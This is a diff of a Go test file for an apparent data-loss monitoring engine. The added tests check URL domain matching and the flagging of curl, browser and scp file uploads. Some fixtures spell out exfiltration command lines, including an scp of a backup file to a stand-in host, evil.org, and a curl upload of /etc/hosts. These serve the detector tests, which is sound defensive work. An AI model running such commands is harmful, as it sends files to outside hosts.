@@ -17,6 +17,18 @@ func TestDomainBoundaryMatching(t *testing.T) {
 	if !matchesDomainInURL("https://sub.x.com/home", "x.com") {
 		t.Fatal("x.com failed to match sub.x.com")
 	}
+	if !matchesDomainInURL("https://myx.com.x.com/home", "x.com") {
+		t.Fatal("x.com failed to match myx.com.x.com")
+	}
+	if !matchesDomainInURL("https://user@facebook.com/login", "facebook.com") {
+		t.Fatal("facebook.com failed to match URL with userinfo")
+	}
+	if matchesDomainInURL("https://github.com/org/repo/blob/main/deploy.temp.sh", "temp.sh") {
+		t.Fatal("temp.sh falsely matched file extension in URL path")
+	}
+	if !matchesDomainInURL("https://www.icloud.com/mail/inbox", "icloud.com/mail") {
+		t.Fatal("icloud.com/mail failed to match path prefix")
+	}
 }
 
 func TestEvaluateWindowsBlockingAndAllowing(t *testing.T) {
@@ -95,6 +107,23 @@ func TestFileUploadWhitelistAndDetection(t *testing.T) {
 	if !flagged3 {
 		t.Fatal("expected non-whitelisted Telegram upload to be flagged")
 	}
+
+	// 4. CLI upload (curl) while a terminal (ghostty) or IDE (code) is focused MUST be flagged (Fix 1.1)
+	flagged4 := engine.OnFileUploadDetected("cli_upload", "/etc/hosts", "curl", []WindowInfo{
+		{ID: "13", WMClass: "ghostty", Title: "zsh - ghostty", Focused: true},
+	})
+	if !flagged4 {
+		t.Fatal("expected CLI upload via curl to be flagged even when ghostty terminal is focused")
+	}
+
+	// 5. Browser upload (appHint: Google Chrome) while Nautilus is focused MUST be treated as browser upload and flagged (Fix 1.2)
+	flagged5 := engine.OnFileUploadDetected("file_picker", "/etc/hosts", "Google Chrome", []WindowInfo{
+		{ID: "14", WMClass: "org.gnome.Nautilus", Title: "Files", Focused: true},
+		{ID: "15", WMClass: "Google-chrome", Title: "Upload - Google Chrome", Focused: false},
+	})
+	if !flagged5 {
+		t.Fatal("expected browser upload to be flagged even when Nautilus window is focused")
+	}
 }
 
 func TestIncognitoTabNameBlockingAndFFmpeg(t *testing.T) {
@@ -134,6 +163,11 @@ func TestIncognitoTabNameBlockingAndFFmpeg(t *testing.T) {
 	// scp to whitelisted work domain must NOT match
 	if tool, _ := matchCLIUploadCommand([]byte("/usr/bin/scp\x00/tmp/report.pdf\x00user@srv.example-corp.com:/tmp/\x00"), "example-corp.com"); tool != "" {
 		t.Fatalf("expected whitelisted scp not to match, got %q", tool)
+	}
+
+	// scp of local file containing whitelisted domain name to external host MUST match (Fix 2.3)
+	if tool, f := matchCLIUploadCommand([]byte("/usr/bin/scp\x00/tmp/example-corp.com-backup.zip\x00user@evil.org:/tmp/\x00"), "example-corp.com"); tool != "scp" || f != "/tmp/example-corp.com-backup.zip" {
+		t.Fatalf("expected scp of local file named example-corp.com-backup.zip to external host to match, got tool=%q file=%q", tool, f)
 	}
 
 	// local-to-local rsync must NOT match
